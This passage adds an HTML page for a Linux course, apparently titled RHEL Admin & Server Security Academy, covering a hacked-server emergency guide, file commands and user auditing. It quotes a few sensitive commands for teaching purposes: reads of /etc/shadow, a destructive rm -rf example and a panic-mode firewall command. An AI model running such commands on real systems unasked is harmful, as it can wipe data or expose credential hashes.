@@ -1,0 +1,1572 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>RHEL Admin &amp; Server Security Academy</title>
+<meta name="description" content="Learn Red Hat Enterprise Linux administration from zero: concepts, labs, security hardening, detecting a hacked server and fixing it fast.">
+<style>
+:root{--bg:#fafaf8;--panel:#fff;--ink:#1c1c1a;--mute:#6b6b66;--line:#e3e2dc;--brand:#c4301c;--brand2:#7a1a0e;--ok:#1a7f4b;--warn:#b26a00;--code:#16181d;--codeink:#e6e6e6;--chip:#f1efe8}
+@media(prefers-color-scheme:dark){:root{--bg:#131311;--panel:#1c1c19;--ink:#ecebe6;--mute:#9a9992;--line:#2e2d29;--brand:#ff6a50;--brand2:#ffb4a6;--ok:#4cc38a;--warn:#f0b24a;--code:#0c0d10;--chip:#26251f}}
+*{box-sizing:border-box}
+body{margin:0;background:var(--bg);color:var(--ink);font:16px/1.65 system-ui,-apple-system,Segoe UI,Roboto,sans-serif}
+header{position:sticky;top:0;z-index:20;background:var(--panel);border-bottom:1px solid var(--line);display:flex;align-items:center;gap:12px;padding:10px 16px}
+header h1{font-size:17px;margin:0;flex:1}
+header h1 span{color:var(--brand)}
+#menuBtn{display:none;background:none;border:1px solid var(--line);border-radius:8px;padding:6px 10px;color:var(--ink);font-size:16px}
+.layout{display:flex;max-width:1280px;margin:0 auto}
+nav{width:290px;flex:none;border-right:1px solid var(--line);padding:16px;height:calc(100vh - 52px);position:sticky;top:52px;overflow:auto}
+nav a{display:block;padding:7px 10px;border-radius:8px;color:var(--ink);text-decoration:none;font-size:14.5px}
+nav a:hover{background:var(--chip)}
+nav a.on{background:var(--brand);color:#fff}
+nav h4{margin:16px 10px 4px;font-size:11px;letter-spacing:.08em;text-transform:uppercase;color:var(--mute)}
+nav .done::after{content:" ✓";color:var(--ok)}
+main{flex:1;min-width:0;padding:24px 28px 80px;max-width:900px}
+h2{font-size:28px;line-height:1.25;margin:.2em 0 .4em}
+h3{font-size:20px;margin:1.6em 0 .4em;padding-top:.6em;border-top:1px solid var(--line)}
+h4{font-size:16px;margin:1.2em 0 .2em}
+p{margin:.6em 0}
+main a:not(.b):not(.card){color:var(--brand)}
+code{background:var(--chip);padding:1px 6px;border-radius:5px;font:13.5px ui-monospace,Menlo,Consolas,monospace}
+pre{background:var(--code);color:var(--codeink);padding:14px 16px;border-radius:10px;overflow:auto;font:13.5px/1.55 ui-monospace,Menlo,Consolas,monospace;position:relative;margin:.8em 0}
+pre code{background:none;padding:0;color:inherit;font:inherit}
+.cp{position:absolute;top:6px;right:6px;background:#2d3139;color:#ddd;border:0;border-radius:6px;font-size:12px;padding:3px 8px;cursor:pointer}
+.card{background:var(--panel);border:1px solid var(--line);border-radius:14px;padding:16px 18px;margin:12px 0}
+.grid{display:grid;grid-template-columns:repeat(auto-fill,minmax(250px,1fr));gap:12px}
+.grid a.card{text-decoration:none;color:inherit;display:block}
+.grid a.card:hover{border-color:var(--brand)}
+.tag{display:inline-block;font-size:12px;background:var(--chip);border-radius:20px;padding:2px 10px;margin-right:6px;color:var(--mute)}
+.call{border-left:4px solid var(--warn);background:var(--chip);padding:10px 14px;border-radius:8px;margin:.9em 0}
+.call.tip{border-color:var(--ok)}
+.call b.l{display:block;font-size:12px;letter-spacing:.06em;text-transform:uppercase}
+ul,ol{padding-left:22px;margin:.5em 0}
+li{margin:.2em 0}
+button.b,a.b{background:var(--brand);color:#fff;border:0;border-radius:9px;padding:8px 14px;font-size:14px;cursor:pointer;text-decoration:none;display:inline-block}
+button.b.alt{background:var(--chip);color:var(--ink);border:1px solid var(--line)}
+details{background:var(--panel);border:1px solid var(--line);border-radius:10px;padding:8px 14px;margin:8px 0}
+summary{cursor:pointer;font-weight:600}
+.q{margin:14px 0;padding:14px;background:var(--panel);border:1px solid var(--line);border-radius:12px}
+.opt{display:block;width:100%;text-align:left;background:var(--bg);color:var(--ink);border:1px solid var(--line);border-radius:8px;padding:8px 12px;margin:6px 0;cursor:pointer;font-size:15px}
+.opt.right{border-color:var(--ok);background:rgba(26,127,75,.12)}
+.opt.wrong{border-color:var(--brand);background:rgba(196,48,28,.12)}
+.why{font-size:14px;color:var(--mute);margin-top:6px}
+table{border-collapse:collapse;width:100%;font-size:14px;background:var(--panel)}
+th,td{border:1px solid var(--line);padding:7px 9px;text-align:left}
+th{background:var(--chip)}
+.term{background:var(--code);color:var(--codeink);border-radius:12px;padding:12px;font:13.5px/1.5 ui-monospace,Menlo,Consolas,monospace}
+.term .out{height:380px;overflow:auto;white-space:pre-wrap;word-break:break-word}
+.term .row{display:flex;gap:8px;margin-top:8px;align-items:center}
+.term input{flex:1;background:transparent;border:0;outline:0;color:inherit;font:inherit}
+.term .p{color:#6fdc8c}
+.bar{height:8px;background:var(--chip);border-radius:8px;overflow:hidden;margin:8px 0}
+.bar i{display:block;height:100%;background:var(--ok)}
+.chk{display:flex;gap:8px;align-items:flex-start;margin:6px 0}
+.chk input{margin-top:6px}
+@media(max-width:860px){#menuBtn{display:block}nav{position:fixed;left:0;top:52px;bottom:0;background:var(--panel);z-index:30;transform:translateX(-100%);transition:.2s;height:auto}nav.open{transform:none}main{padding:18px 16px 80px}}
+</style>
+</head>
+<body>
+<header><button id="menuBtn" aria-label="Menu">☰</button><h1>RHEL Admin &amp; <span>Server Security</span> Academy</h1><a href="../" style="font-size:14px;color:var(--brand)">← Roadmap tracker</a><span class="tag" id="topProg"></span></header>
+<div class="layout"><nav id="nav"></nav><main id="view"></main></div>
+
+<script>
+"use strict";
+/* ================= helpers ================= */
+const esc = s => s.replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;');
+const inl = s => esc(s).replace(/\{\{(.+?)\}\}/g,'<code>$1</code>').replace(/\*\*(.+?)\*\*/g,'<strong>$1</strong>');
+function md(src){
+  const lines = src.replace(/^\n/,'').split('\n'); let out='', list=null, code=null, buf=[];
+  const close=()=>{ if(list){out+='</'+list+'>';list=null;} };
+  for(const raw of lines){
+    if(code!==null){
+      if(raw.trim()==='~~~'){ out+='<pre><button class="cp">copy</button><code>'+esc(buf.join('\n'))+'</code></pre>'; code=null; buf=[]; }
+      else buf.push(raw);
+      continue;
+    }
+    if(raw.startsWith('~~~')){ close(); code=raw.slice(3).trim(); buf=[]; continue; }
+    if(raw.startsWith('### ')){ close(); out+='<h4>'+inl(raw.slice(4))+'</h4>'; continue; }
+    if(raw.startsWith('## ')){ close(); out+='<h4 style="font-size:17px;color:var(--brand)">'+inl(raw.slice(3))+'</h4>'; continue; }
+    if(raw.startsWith('!! ')){ close(); out+='<div class="call"><b class="l">⚠ Safety / warning</b>'+inl(raw.slice(3))+'</div>'; continue; }
+    if(raw.startsWith('TIP ')){ close(); out+='<div class="call tip"><b class="l">Tip</b>'+inl(raw.slice(4))+'</div>'; continue; }
+    let m;
+    if((m=raw.match(/^- (.*)/))){ if(list!=='ul'){close();out+='<ul>';list='ul';} out+='<li>'+inl(m[1])+'</li>'; continue; }
+    if((m=raw.match(/^\d+\. (.*)/))){ if(list!=='ol'){close();out+='<ol>';list='ol';} out+='<li>'+inl(m[1])+'</li>'; continue; }
+    if(raw.trim()===''){ close(); continue; }
+    close(); out+='<p>'+inl(raw)+'</p>';
+  }
+  close(); return out;
+}
+let store={};
+try{ store=JSON.parse(localStorage.getItem('rhelAcademy')||'{}'); }catch(e){}
+const save=()=>{ try{ localStorage.setItem('rhelAcademy',JSON.stringify(store)); }catch(e){} };
+const st=id=>(store[id]=store[id]||{video:false,lab:false,asg:false,score:null,chk:{}});
+
+/* ================= COURSE CONTENT ================= */
+const EMERGENCY = String.raw`
+!! Work on a COPY or a snapshot where possible. If you think root is compromised, the safest fix is to REBUILD the server from a clean image and restore data from a known-good backup. Cleaning in place can never be proven 100% safe.
+## Minute 0-5: Stay calm, take a snapshot, keep evidence
+1. Do NOT reboot and do NOT delete files yet. Reboot destroys running-process evidence.
+2. In IBM Cloud VPC: take a snapshot of the boot and data volumes (this is your forensic copy and your safety net).
+3. Open a second SSH session so you do not lose access.
+~~~ bash
+# save volatile evidence to a file (stored OFF the server later)
+mkdir -p /root/ir && cd /root/ir
+date > time.txt; hostname >> time.txt
+w > w.txt; last -ai | head -50 > last.txt
+ps auxwwf > ps.txt; ss -tunap > ss.txt; ss -tulpn > listen.txt
+crontab -l > root-cron.txt 2>&1; ls -la /etc/cron.* /var/spool/cron > cron-files.txt
+~~~
+## Minute 5-10: Contain (stop the bleeding)
+- Block the attacker IP, or cut inbound traffic with the IBM Cloud security group (remove all inbound rules except your own IP on port 22). This is cleaner than touching the OS.
+~~~ bash
+# drop a single attacker IP right now (runtime + permanent)
+firewall-cmd --add-rich-rule='rule family="ipv4" source address="203.0.113.77" drop'
+firewall-cmd --permanent --add-rich-rule='rule family="ipv4" source address="203.0.113.77" drop'
+# kill the attacker's SSH session (find tty/PID with: w  and  ps -t pts/1)
+pkill -KILL -t pts/1
+~~~
+!! {{firewall-cmd --panic-on}} drops ALL traffic, including your own SSH session. Use it only from the cloud console (VNC/serial console), never over SSH.
+## Minute 10-20: Find and remove the persistence
+- Kill the malicious process, then remove what restarts it: cron, systemd units, authorized_keys, new users, rc/profile scripts.
+~~~ bash
+kill -9 <PID>                         # the suspicious PID from ps/ss
+ls -l /proc/<PID>/exe                 # where the binary lives (do before killing)
+systemctl list-unit-files --state=enabled | less
+find / -xdev -newermt "2 days ago" -type f 2>/dev/null | grep -v -E "^/(proc|sys|run)" | head -100
+awk -F: '$3==0{print $1}' /etc/passwd          # only root should appear
+cat /root/.ssh/authorized_keys ~/.ssh/authorized_keys
+~~~
+## Minute 20-40: Reset every secret
+- Change ALL passwords, SSH keys, database passwords, API keys, .env files, JWT secrets, cloud API keys. Assume anything on the server was read.
+- Rotate the IBM Cloud API key and any Let's Encrypt/DNS tokens kept on the box.
+## Then: Recover properly
+1. Provision a NEW clean RHEL VSI, apply the hardening checklist (Day 11).
+2. Restore data (MySQL dump, uploads) from a backup taken BEFORE the intrusion date.
+3. Switch traffic (floating IP / DNS) to the new server. Destroy the old one after the investigation.
+4. Write a post-mortem: how did they get in, what was touched, what changed so it cannot happen again.
+`;
+
+const LESSONS = [
+/* ---------------------------------------------------------------- D1 */
+{id:'d1',mod:'Module 1: Linux Fundamentals',day:1,title:'Introduction to RHEL and Linux Architecture',time:'90 min',
+videos:[['StarAgile Linux course: Class 1 (Linux introduction)',null],['RH124 Chapter 1 and 2: Getting started, accessing the command line',null],['Search YouTube: Red Hat Enterprise Linux 9 beginner introduction','https://www.youtube.com/results?search_query=red+hat+enterprise+linux+9+beginner+introduction'],['Official RHEL 9 documentation','https://docs.redhat.com/en/documentation/red_hat_enterprise_linux/9']],
+intro:String.raw`
+## What is Linux?
+An **operating system (OS)** is the software that sits between your hardware (CPU, RAM, disk, network card) and your programs (Nginx, Java, MySQL). It decides who gets how much CPU, where data is stored and which program may talk to the network.
+
+**Linux** is strictly the **kernel**, the core of the OS, started by Linus Torvalds in 1991. When people say "Linux" they usually mean the whole system: kernel + GNU tools (ls, cp, bash) + a package manager + a service manager (systemd).
+- **Open source:** anyone can read, change and share the code.
+- **Multi-user and multitasking:** many users and many programs at the same time. This is why one server can run Nginx, Spring Boot and MySQL together.
+- **Stable and secure by design:** permissions on every file, separate users for every service.
+- Linux runs almost all cloud servers, containers (Docker and Kubernetes use Linux features), routers and Android.
+
+## What is Red Hat Enterprise Linux (RHEL)?
+RHEL is a **commercial, enterprise-grade distribution** of Linux made by Red Hat (owned by IBM). A **distribution** is the kernel plus a chosen set of software, tested together.
+
+What you pay the subscription for:
+- Security patches and bug fixes for about 10 years per major version (RHEL 9 and RHEL 10 are current).
+- Official support and certified hardware and cloud (IBM Cloud VPC offers RHEL images).
+- Tools such as {{subscription-manager}} and Red Hat Insights.
+
+## Linux versus RHEL
+- **Linux** = the kernel (engine). **RHEL** = the complete car, tested, supported and sold with a warranty.
+- **RHEL family:** RHEL, AlmaLinux, Rocky Linux, CentOS Stream, Fedora (the upstream test bed). Commands are almost identical, so you can practise on AlmaLinux or Rocky for free.
+- **Debian family:** Ubuntu, Debian. Different tools:
+- Packages: RHEL uses {{dnf}} and {{rpm}}; Ubuntu uses {{apt}} and {{dpkg}}.
+- Admin group: RHEL uses {{wheel}}; Ubuntu uses {{sudo}}.
+- Firewall: RHEL uses {{firewalld}}; Ubuntu uses {{ufw}}.
+- Mandatory access control: RHEL uses **SELinux**; Ubuntu uses AppArmor.
+- Auth log: RHEL uses {{/var/log/secure}}; Ubuntu uses {{/var/log/auth.log}}.
+TIP Free practice options: RHEL Developer subscription (free, developers.redhat.com), AlmaLinux 9 or Rocky Linux 9 in VirtualBox/UTM, or a small test VSI on IBM Cloud. Never practise on production.
+`,
+concept:String.raw`
+## Kernel, shell and terminal
+~~~ text
+ You type:   ls -l                       <- Terminal (the window / the screen)
+                |
+          Shell (bash)                   <- reads your text, finds the program
+                |
+          Program (/usr/bin/ls)          <- does the job
+                |  system call
+          Kernel                         <- the only one allowed to touch hardware
+                |
+          Hardware: CPU, RAM, Disk, Network
+~~~
+- **Kernel:** manages CPU time, memory, disks, devices and network. Check with {{uname -r}}.
+- **Shell:** a program that reads your command and runs it. RHEL default is **bash**.
+- **Terminal:** only the window that shows text and takes your keystrokes. Over SSH, your terminal is on your laptop and the shell runs on the server.
+- **Prompt:** {{[ops@web01 ~]$}} means user ops, host web01, directory ~ (home). {{$}} = normal user, {{#}} = root.
+
+## Filesystem hierarchy (FHS)
+Linux has ONE tree starting at {{/}} (root directory). There are no drive letters like C:.
+- {{/}} top of everything. {{/root}} home of the root user (not the same as /).
+- {{/etc}} configuration files (nginx, ssh, fstab). Most admin work happens here.
+- {{/var}} changing data: {{/var/log}} logs, {{/var/lib/mysql}} database files, {{/var/www}} websites.
+- {{/home}} home folders of normal users.
+- {{/usr}} installed programs and libraries. {{/bin}} and {{/sbin}} are links to {{/usr/bin}} and {{/usr/sbin}} on RHEL 9.
+- {{/tmp}} temporary files (anyone can write, attackers love it).
+- {{/boot}} kernel and bootloader. {{/dev}} devices. {{/proc}} and {{/sys}} live kernel information (not real files).
+- {{/opt}} third-party software. {{/srv}} data served by services. {{/mnt}} temporary mounts.
+
+## How RHEL boots (needed later for troubleshooting)
+1. Firmware (BIOS/UEFI) starts. 2. **GRUB2** bootloader loads the kernel. 3. **Kernel + initramfs** start and mount the root disk. 4. **systemd** becomes PID 1 and starts all services. 5. systemd reaches a **target** (multi-user.target for servers). 6. You log in via SSH.
+`,
+why:String.raw`
+## Why administrators need this
+Every problem you will ever debug (a 502 error, a full disk, a hacked server) is solved by knowing which layer is broken: application, service, kernel, disk or network. The filesystem map tells you where to look: configs in /etc, logs in /var/log, data in /var/lib.
+
+## Production use case: your 3-server design
+- **Web VSI (RHEL):** Nginx, SSL, many domains. Config in {{/etc/nginx}}, sites in {{/var/www}}, logs in {{/var/log/nginx}}.
+- **App VSI (RHEL):** Docker, Spring Boot, Redis. Docker data in {{/var/lib/docker}}.
+- **DB VSI (RHEL):** MySQL in {{/var/lib/mysql}}, ClickHouse in {{/var/lib/clickhouse}}. Big data disk mounted separately.
+- Each server has one job. If a server is hacked, the damage stays limited to that job, and that is a core security idea you will use in the security lessons.
+`,
+commands:String.raw`
+~~~ bash
+cat /etc/os-release       # which OS and version
+uname -r                  # kernel version
+uname -a                  # everything about the kernel
+hostnamectl               # hostname, OS, kernel, virtualization
+whoami                    # current user
+id                        # user id, group ids
+pwd                       # present working directory
+ls -lah /                 # list the top of the tree
+uptime                    # how long up, load average
+free -h                   # memory
+df -h                     # disk space
+ip a                      # network interfaces and IPs
+systemctl status sshd     # is the SSH service running
+~~~
+### Options explained
+- {{ls -l}} long format (permissions, owner, size, date). {{-a}} include hidden files (names starting with a dot). {{-h}} human sizes (K, M, G).
+- {{uname -r}} kernel release only. {{-a}} all fields. {{-m}} CPU architecture.
+- {{free -h}} {{-h}} human readable. {{-m}} megabytes. {{available}} column is what really matters, not {{free}}.
+- {{df -h}} filesystem usage. {{-h}} human readable. {{-T}} show filesystem type (xfs). {{-i}} inode usage (disk can be "full" with free space if inodes run out).
+- {{ip a}} short for {{ip address show}}. {{-br a}} brief one-line view.
+- {{systemctl status NAME}} shows state, PID, recent log lines. Press q to quit.
+`,
+labs:String.raw`
+Do these on your practice VM, not on production.
+~~~ bash
+# Lab 1: identify your system
+cat /etc/os-release
+uname -r
+hostnamectl
+
+# Lab 2: walk the tree
+cd /
+ls
+cd /etc && ls | head -20
+cd /var/log && ls -lh
+cd ~               # go home
+pwd
+
+# Lab 3: resource view
+uptime; free -h; df -h; lscpu | head -15
+
+# Lab 4: what is running
+systemctl status sshd
+ps aux | head
+~~~
+`,
+labChecks:['Run all Lab 1 commands and note the RHEL version and kernel','Explain what each of /etc, /var, /home, /usr is for without notes','Find the SSH service status and the amount of free memory','Use the Practice Terminal tab for 5 commands'],
+mistakes:String.raw`
+- Confusing {{/}} (root of the tree) with {{/root}} (root user's home).
+- Using {{rm -rf /something}} with a typo or a space. Always {{ls}} the path first.
+- Reading the "free" memory column and panicking. Linux caches disk in RAM; look at "available".
+- Forgetting commands are **case sensitive**: {{Ls}} is not {{ls}}.
+- Working as root all day. Use a normal user and {{sudo}} only when needed.
+`,
+interview:[
+['What is the difference between Linux and RHEL?','Linux is the kernel. RHEL is a complete enterprise distribution built around the Linux kernel, with tested packages, long-term security updates, support and certifications.'],
+['What are kernel, shell and terminal?','The kernel controls hardware and resources. The shell (bash) interprets commands. The terminal is the window used to type them.'],
+['What is stored in /etc, /var and /home?','/etc holds configuration, /var holds changing data such as logs and databases, /home holds user files.'],
+['What is PID 1 on RHEL?','systemd. It is the first process, starts all other services and manages them.'],
+['Name three differences between RHEL and Ubuntu.','dnf/rpm vs apt/dpkg, firewalld vs ufw, SELinux vs AppArmor; also wheel vs sudo group and /var/log/secure vs /var/log/auth.log.']],
+assignment:String.raw`
+1. Install AlmaLinux 9, Rocky 9 or RHEL 9 in a VM. Create a normal user.
+2. Write in a text file: OS version, kernel version, total RAM, disk size, IP address (use the lab commands).
+3. Draw the filesystem tree from memory with one line on what each folder holds.
+4. Watch RH124 chapter 1 and 2 (or the matching StarAgile class) and write 5 lines of notes.
+`,
+quiz:[
+{q:'Which directory holds most configuration files?',o:['/var','/etc','/usr','/opt'],a:1,w:'/etc is the configuration directory.'},
+{q:'Which is strictly the Linux kernel?',o:['bash','The component that controls CPU, memory and devices','The terminal window','dnf'],a:1,w:'The kernel is the core that manages hardware.'},
+{q:'Which package manager does RHEL use?',o:['apt','pacman','dnf','zypper'],a:2,w:'RHEL uses dnf (with rpm underneath).'},
+{q:'Where do MySQL data files usually live?',o:['/etc/mysql','/var/lib/mysql','/home/mysql','/opt/db'],a:1,w:'Database data lives under /var/lib.'}]},
+
+/* ---------------------------------------------------------------- D2 */
+{id:'d2',mod:'Module 1: Linux Fundamentals',day:2,title:'Working with Files, Directories and Text',time:'90 min',
+videos:[['StarAgile Linux course: file and directory commands class',null],['RH124 Chapter 3: Managing files from the command line',null],['Search YouTube: Linux file management commands RHEL','https://www.youtube.com/results?search_query=linux+file+management+commands+cp+mv+rm+find+grep']],
+intro:String.raw`
+## Topic
+Every administrator task is: move around, read files, change files, search files. These commands are your hands and eyes. In security work they are also how you search logs for an intruder.
+
+## Concepts
+- **Absolute path** starts with {{/}} (example {{/etc/nginx/nginx.conf}}). **Relative path** starts from where you are ({{../logs}}).
+- {{~}} = your home. {{.}} = current directory. {{..}} = parent directory.
+- A file name starting with {{.}} is **hidden** (example {{.ssh}}, {{.bash_history}}). Attackers hide files this way.
+- **Pipe** {{|}} sends the output of one command into the next. **Redirect** {{>}} writes to a file (overwrites), {{>>}} appends, {{2>}} sends errors.
+- **Wildcards:** {{*}} any characters, {{?}} one character.
+`,
+concept:String.raw`
+## Why admins need it, and production example
+When Nginx returns errors, you do: {{tail -f /var/log/nginx/error.log}}, then {{grep}} for the domain, then {{less}} the config. When disk is full: {{du}} and {{find}} locate the huge file. When you suspect a hack: {{find}} files changed in the last 2 days. Today you learn these tools.
+`,
+why:'',
+commands:String.raw`
+~~~ bash
+ls -lah                      # list with details, hidden files, human sizes
+cd /var/log ; cd - ; cd ~    # go, go back, go home
+mkdir -p /tmp/lab/a/b        # create nested directories
+touch file1                  # create empty file or update its time
+cp -a src dst                # copy keeping permissions and times
+mv old new                   # move or rename
+rm file ; rm -r dir          # delete file ; delete directory tree
+cat file ; less file         # show whole file ; page through it
+head -n 20 file ; tail -n 20 file ; tail -f file
+grep -rin "error" /var/log/nginx/
+find /var -type f -size +100M
+wc -l file ; sort file | uniq -c | sort -rn | head
+cut -d: -f1 /etc/passwd
+awk -F: '{print $1,$3}' /etc/passwd
+sed -i.bak 's/old/new/g' file
+du -sh /var/* | sort -h
+~~~
+### Options explained
+- {{cp -a}} archive mode (recursive and keeps owner, permissions, time). {{-r}} recursive only. {{-i}} ask before overwriting.
+- {{rm -r}} recursive (directories). {{-f}} force, no questions. {{-i}} ask. **{{rm -rf}} has no recycle bin.**
+- {{mkdir -p}} create parents, no error if exists.
+- {{tail -n 20}} last 20 lines. {{-f}} follow new lines live (logs). {{-F}} keeps following after log rotation.
+- {{grep -r}} search folders recursively. {{-i}} ignore case. {{-n}} show line numbers. {{-v}} invert (lines NOT matching). {{-c}} count. {{-E}} extended regex.
+- {{find PATH -type f}} files only ({{d}} directories). {{-name "*.log"}} by name. {{-size +100M}} bigger than 100 MB. {{-mtime -2}} changed in last 2 days. {{-user NAME}} owned by. {{-perm -4000}} has SUID bit. {{-xdev}} stay on one filesystem.
+- {{sort -n}} numeric. {{-r}} reverse. {{uniq -c}} count duplicates (input must be sorted).
+- {{cut -d: -f1}} delimiter ":" and field 1.
+- {{sed -i.bak}} edit in place and keep a {{.bak}} backup. Always keep the backup.
+- {{du -sh}} -s summary, -h human readable. {{df}} shows filesystem free space; {{du}} shows what is using it.
+`,
+labs:String.raw`
+~~~ bash
+# Lab 1: build and clean a workspace
+mkdir -p ~/lab/{logs,conf,backup}
+cd ~/lab && touch logs/app.log conf/app.conf
+printf "INFO start\nERROR db down\nINFO ok\nERROR disk full\n" > logs/app.log
+cp -a conf backup/ && ls -R
+
+# Lab 2: log analysis
+grep -n ERROR logs/app.log
+grep -c ERROR logs/app.log
+grep -v INFO logs/app.log
+
+# Lab 3: find big files and recent files
+sudo find /var -type f -size +50M 2>/dev/null
+find ~ -type f -mtime -1
+
+# Lab 4: top talkers (sample access log)
+printf "1.1.1.1\n2.2.2.2\n1.1.1.1\n1.1.1.1\n" | sort | uniq -c | sort -rn
+~~~
+!! Before every {{rm -r}} run the same path with {{ls}} first. Never run {{rm -rf}} with a variable that could be empty (for example {{rm -rf $DIR/}}).
+`,
+labChecks:['Create the ~/lab structure and copy conf to backup','Count ERROR lines with grep -c','Find files bigger than 50MB under /var','Explain difference between > and >>'],
+mistakes:String.raw`
+- {{>}} overwrites the file; use {{>>}} to append. Overwriting a config by accident is common.
+- {{rm -rf /var/log /*}}: a stray space deletes everything.
+- {{uniq}} without {{sort}} gives wrong counts.
+- {{grep}} with spaces needs quotes: {{grep "disk full" file}}.
+- {{sed -i}} without a backup suffix on a production config.
+`,
+interview:[
+['Difference between > and >> ?','> overwrites the file, >> appends to it.'],
+['How do you find files larger than 100 MB?','find / -xdev -type f -size +100M 2>/dev/null'],
+['How do you watch a log live?','tail -f /var/log/nginx/error.log (or tail -F to survive log rotation).'],
+['What does the pipe do?','It sends the output of the left command as input to the right command.'],
+['df vs du?','df shows free/used space of filesystems; du shows how much space files/directories use.']],
+assignment:String.raw`
+1. In your lab folder create a fake access.log with 10 lines (IP, URL, status). Write a one-line command that prints the 3 IPs with the most requests.
+2. Find the 5 largest directories under /var using {{du}} and {{sort}}.
+3. List all files in /etc modified in the last 7 days.
+4. Write 10 commands from today on a cheat card in your own words.
+`,
+quiz:[
+{q:'Which command follows a log file live?',o:['cat -f','tail -f','head -f','less -n'],a:1,w:'tail -f follows new lines as they are written.'},
+{q:'What does grep -v do?',o:['Verbose','Shows lines NOT matching','Version','Validates syntax'],a:1,w:'-v inverts the match.'},
+{q:'What does > do to an existing file?',o:['Appends','Overwrites it','Deletes the folder','Copies it'],a:1,w:'> truncates and overwrites.'},
+{q:'Which finds files changed in last 2 days?',o:['find / -mtime -2','find / -size 2','find / -user 2','grep -2'],a:0,w:'-mtime -2 means modified less than 2 days ago.'}]},
+
+/* ---------------------------------------------------------------- D3 */
+{id:'d3',mod:'Module 2: Users and Permissions',day:3,title:'Users, Groups, sudo and Account Security',time:'90 min',
+videos:[['StarAgile Linux course: user and group management class',null],['RH124 Chapter 5: Managing local users and groups',null],['Search YouTube: RHEL 9 user management sudo wheel','https://www.youtube.com/results?search_query=rhel+9+user+group+management+sudo+wheel']],
+intro:String.raw`
+## Concept
+Linux gives every person and every program an identity: a **user** (UID) and one or more **groups** (GID). Permissions decide what that identity can read, write or run.
+- **root** (UID 0) can do anything. It is the number-one target for attackers.
+- **System users** (UID below 1000 on RHEL) run services: {{nginx}}, {{mysql}}, {{redis}}. They have no login shell ({{/sbin/nologin}}). If Nginx is hacked, the attacker is only user "nginx", not root. This is **least privilege**.
+- **Normal users** (UID 1000+) are people. Admins get the **wheel** group to use {{sudo}}.
+
+## Important files
+- {{/etc/passwd}} user list (name:x:UID:GID:comment:home:shell). Readable by everyone.
+- {{/etc/shadow}} password hashes. Only root can read.
+- {{/etc/group}} groups. {{/etc/sudoers}} and {{/etc/sudoers.d/}} who may use sudo.
+`,
+concept:String.raw`
+## Why this matters for security
+Most break-ins end with the attacker making a **new user**, a **second UID-0 account**, or adding their own **SSH key**. If you know what normal looks like, you spot it in seconds. In production: one named account per human (no shared "admin" login), no direct root SSH, sudo gives an audit trail in {{/var/log/secure}}.
+`,
+why:'',
+commands:String.raw`
+~~~ bash
+sudo useradd -m -s /bin/bash -G wheel alice     # create admin user
+sudo passwd alice                               # set password
+id alice ; groups alice
+sudo usermod -aG docker alice                   # ADD to a group (note the -a)
+sudo usermod -L alice                           # lock account
+sudo usermod -U alice                           # unlock
+sudo chage -M 90 -W 7 alice                     # password expires in 90 days, warn 7
+sudo chage -l alice                             # show aging info
+sudo userdel -r alice                           # delete user and home
+sudo visudo                                     # edit sudoers safely
+sudo -l                                         # what may I run with sudo
+su - alice                                      # switch user with environment
+# security audits
+awk -F: '$3==0{print $1}' /etc/passwd           # who has UID 0 (only root!)
+sudo awk -F: '($2==""){print $1}' /etc/shadow   # accounts with EMPTY password
+grep -v nologin /etc/passwd | grep -v false     # accounts that can log in
+getent group wheel                              # who is admin
+~~~
+### Options explained
+- {{useradd -m}} create home directory. {{-s}} login shell. {{-G}} extra groups (comma separated). {{-u}} choose UID. {{-r}} system account.
+- {{usermod -aG}} **append** to groups. Without {{-a}}, {{-G}} REPLACES all groups and can remove the user from wheel.
+- {{userdel -r}} also remove home directory and mail.
+- {{chage -M}} maximum days. {{-W}} warning days. {{-E date}} account expiry date. {{-l}} list.
+- {{su -}} the dash gives a full login environment. {{sudo -i}} gives a root login shell.
+!! Always use {{visudo}}, never edit /etc/sudoers with a normal editor: a syntax error can lock out every sudo user. For extra rules create a file in {{/etc/sudoers.d/}} and check with {{visudo -c}}.
+`,
+labs:String.raw`
+~~~ bash
+# Lab on a practice VM
+sudo useradd -m -s /bin/bash devops1 && sudo passwd devops1
+sudo useradd -m -s /bin/bash viewer1 && sudo passwd viewer1
+sudo usermod -aG wheel devops1
+su - devops1 -c "sudo -l"            # works
+su - viewer1 -c "sudo -l"            # denied
+sudo grep devops1 /var/log/secure | tail    # sudo audit trail
+
+# Security audit script
+echo "UID 0 accounts:"; awk -F: '$3==0{print $1}' /etc/passwd
+echo "Login-capable accounts:"; grep -vE 'nologin|false' /etc/passwd | cut -d: -f1
+echo "Empty passwords:"; sudo awk -F: '($2==""){print $1}' /etc/shadow
+~~~
+`,
+labChecks:['Create devops1 (admin) and viewer1 (no sudo) and prove the difference','Run the 3 audit commands and understand every line of output','Lock and unlock viewer1','Find the sudo usage in /var/log/secure'],
+mistakes:String.raw`
+- {{usermod -G wheel user}} without {{-a}} wipes the other groups.
+- Sharing one login among the team: no accountability.
+- Leaving default or old accounts of ex-employees active. Lock and remove them the day they leave.
+- Giving {{ALL=(ALL) NOPASSWD: ALL}} to everyone for convenience.
+- Running the application (Java/Node) as root. Create a service user instead.
+`,
+interview:[
+['What is the wheel group?','On RHEL, members of wheel are allowed to use sudo (configured in /etc/sudoers).'],
+['Where are passwords stored?','Hashed in /etc/shadow, readable only by root.'],
+['How do you check if a hacker added a root-level account?','awk -F: \'$3==0\' /etc/passwd should list only root. Also review new lines in /etc/passwd and /etc/shadow.'],
+['Why do services run as separate users?','Least privilege: if the service is compromised the attacker only gets that user\'s rights, not root.'],
+['usermod -G vs -aG?','-G replaces the supplementary groups; -aG appends to them.']],
+assignment:String.raw`
+1. Create users: {{ops1}} (sudo), {{dev1}} (no sudo), and a service user {{springapp}} with {{/sbin/nologin}}.
+2. Set password expiry of 60 days for ops1.
+3. Write a 5-line shell script {{audit-users.sh}} that prints UID-0 users, empty-password users and login shells in use.
+4. Read {{man sudoers}} intro and explain what {{NOPASSWD}} does and why it is risky.
+`,
+quiz:[
+{q:'Which UID is root?',o:['1','0','1000','100'],a:1,w:'root always has UID 0.'},
+{q:'Safe way to edit sudo rules?',o:['vi /etc/sudoers','visudo','nano /etc/passwd','echo >> sudoers'],a:1,w:'visudo validates syntax before saving.'},
+{q:'A suspicious second account with UID 0 means...',o:['Normal setup','Likely a backdoor with root rights','A service user','A backup user'],a:1,w:'Only root should have UID 0.'},
